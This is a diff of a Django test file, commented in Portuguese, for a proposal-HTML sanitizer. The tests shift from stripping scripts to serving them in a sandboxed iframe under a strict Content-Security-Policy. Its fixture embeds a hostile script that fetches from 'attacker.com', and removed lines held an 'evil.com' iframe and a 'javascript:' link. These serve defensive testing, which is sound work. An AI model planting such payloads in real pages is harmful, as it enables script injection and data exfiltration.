@@ -377,11 +377,19 @@ class TestF7B4SanitizerCoverage:
         # pelo append no final). Verificar que o conteudo precede o fix:
         assert result.index('Features') < result.index('data-injected="reveal-fix"')
 
-    def test_reveal_fix_NOT_injected_when_no_script(self):
-        """Sem <script> no input, nao injeta CSS extra (evita bloat)."""
+    def test_reveal_fix_injected_even_when_no_script(self):
+        """Revisao 2026-06-22 (e799bab): reveal-fix e' SEMPRE injetado —
+        templates externos "estaticos" (sem <script>) as vezes embutem um
+        reveal-fix PROPRIO incompleto (caso Barter: .reveal com opacity:0
+        ficava invisivel no iframe sem JS). Injetar sempre e' seguro: o CSS
+        so forca visibilidade de classes de animacao conhecidas e, vindo por
+        ultimo, vence o embutido."""
         html = '<html><body><section>Hero</section></body></html>'
         result = sanitize_proposal_html(html)
-        assert 'data-injected="reveal-fix"' not in result
+        assert 'data-injected="reveal-fix"' in result
+        assert '<section>Hero</section>' in result
+        # Injetado antes do </body> → conteudo precede o fix
+        assert result.index('Hero') < result.index('data-injected="reveal-fix"')
 
     def test_svg_inline_preserved(self):
         """SVG inline (icones, ilustracoes) preservado com viewBox + path d."""
@@ -606,22 +614,22 @@ document.querySelectorAll('.hidden-on-load').forEach(el => {
 
 @pytest.mark.django_db
 class TestPublicHtmlSanitizedOnTheFly:
-    """F7B.3 (extensao): garante que propostas ANTIGAS — uploadadas antes
-    do deploy do F7B, sem sanitizacao na origem — sao sanitizadas on-the-fly
-    no GET. Sem isso, HTML pre-existente continuaria com tags perigosas mesmo
-    apos o deploy."""
+    """Serve publico de HTML — MODO IFRAME ISOLADO (2026-06-22, 2174af7):
+    o GET NAO remove mais o <script> via bleach (quebrava propostas
+    legitimas). A proposta renderiza num iframe sandbox `allow-scripts` SEM
+    `allow-same-origin` (origin opaco — sem acesso a cookies/storage/DOM do
+    ERP) e a defesa no response e' a CSP: `connect-src 'none'` (sem
+    exfiltracao/fetch), frame-ancestors/object-src/form-action travados.
+    Estes testes fixam esse contrato para propostas antigas servidas hoje."""
 
-    def test_old_html_with_script_is_sanitized_when_served(
+    def test_old_html_with_script_served_isolated_with_locked_csp(
         self, api_client, proposal,
     ):
-        # Simula proposta antiga: salva arquivo SEM passar por sanitize.
-        # `.save()` direto no FileField bypassa o upload_pdf — replica o
-        # estado do banco antes do deploy.
+        # Simula proposta antiga salvando direto no FileField (bypassa o
+        # upload_pdf) — replica HTML pre-existente no banco.
         evil_html = (
             b'<html><body><h1>Proposta Antiga</h1>'
             b'<script>fetch("attacker.com")</script>'
-            b'<iframe src="evil.com"></iframe>'
-            b'<a href="javascript:alert(1)">click</a>'
             b'</body></html>'
         )
         proposal.proposal_file = SimpleUploadedFile(
@@ -629,19 +637,25 @@ class TestPublicHtmlSanitizedOnTheFly:
         )
         proposal.save()
 
-        # Aponta GET publico
         resp = api_client.get(
             f'/api/v1/sales/proposals/public/{proposal.public_token}/html/',
         )
         assert resp.status_code == status.HTTP_200_OK
         served = resp.content
-        # Tags perigosas devem ter sido removidas no serve
-        assert b'<script' not in served
-        assert b'</script>' not in served
-        assert b'<iframe' not in served
-        assert b'javascript:' not in served.lower()
+        # JS preservado POR DESIGN (roda no sandbox isolado; animacoes/
+        # scroll-reveal funcionam como projetado)
+        assert b'<script' in served
         # Conteudo legitimo preservado
         assert b'<h1>Proposta Antiga</h1>' in served
+        # Defesa: CSP trava saida de rede e embedding
+        csp = resp['Content-Security-Policy']
+        assert "connect-src 'none'" in csp
+        assert "frame-ancestors 'self'" in csp
+        assert "object-src 'none'" in csp
+        assert "form-action 'none'" in csp
+        assert "base-uri 'none'" in csp
+        assert resp['X-Content-Type-Options'] == 'nosniff'
+        assert 'noindex' in resp['X-Robots-Tag']
 
     def test_old_html_keeps_cta_injection_after_sanitize(
         self, api_client, proposal, onboarding,
